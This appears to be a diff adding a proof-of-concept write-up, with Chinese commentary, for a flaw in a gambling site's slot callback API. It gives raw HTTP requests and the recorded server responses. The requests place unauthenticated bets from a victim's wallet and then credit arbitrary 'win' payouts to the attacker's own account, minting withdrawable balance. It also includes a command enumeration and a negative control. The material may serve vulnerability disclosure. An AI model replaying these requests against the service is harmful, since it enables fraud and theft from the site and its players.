@@ -1,0 +1,46 @@
+POST /api/slot/callback HTTP/1.1
+Host: growi.gg
+Content-Type: application/json
+
+{"command":"bet","playerId":"<VICTIM_PLAYER_ID>","sessionId":"x","currency":"DLS","amount":0.01,"transactionId":"wt-89c23149f0"}
+
+--- 实测回显 1：用受害人钱包造出真实交易（无任何认证头） ---
+HTTP/1.1 200 OK
+{"result":0,"status":"OK","statusCode":"OK","data":{"balance":46.01},"balance":46.01}
+
+POST /api/slot/callback HTTP/1.1
+Host: growi.gg
+Content-Type: application/json
+
+{"command":"win","playerId":"<OWN_USER_OBJECTID>","sessionId":"x","currency":"DLS","amount":1000,"winAmount":1000,"transactionId":"wt-89c23149f0","roundId":"wt-89c23149f0","betId":"wt-89c23149f0"}
+
+--- 实测回显 2：交易属于受害人，playerId 却是攻击者自己，仍派彩成功 ---
+HTTP/1.1 200 OK
+{"result":0,"status":"OK","statusCode":"OK","data":{"balance":1000},"balance":1000}
+
+GET /api/auth/me HTTP/1.1
+Host: growi.gg
+x-auth-token: <OWN_JWT>
+
+--- 实测回显 3：派彩直接落到站点可提现 balance（内部单位 ×1000） ---
+HTTP/1.1 200 OK
+{"balance":1000000,"stats":{"bet":0,"win":1000000,...}}
+
+--- 阴性对照 ---
+win 带 141 个随机不存在的 transactionId → 均为 {"result":0,...} 但余额不变
+=> win 只要求 transactionId 真实存在，不校验归属；不存在时静默不记账
+
+--- 命令枚举（137 个候选） ---
+真实现：authenticate / balance / bet / win / cancel / status
+默认 stub：rollback / credit / debit / refund / exchange / convert / deposit / withdraw / transfer 等
+stub 响应 {"result":0,"data":{}} 与随机命令响应逐字节相同，不可用于直接入账
+
+--- 为什么这是铸币而非 IDOR ---
+win 的入账目标是请求体中的 playerId 对应的站点账户；
+交易凭据（transactionId）可以由任意第三方钱包的 bet 产生；
+两者之间没有绑定校验 => 任意人可用 1 分钱成本换取任意额度的派彩入账。
+实测 amount=1000 → balance +1,000,000（内部单位）。
+
+--- 未验证边界（如实记录） ---
+余额入账已坐实（balance 0→1,000,000、stats.win 0→1,000,000）；
+本轮未实际发起提现并跟踪到落地状态，故不宣称资金已到账。
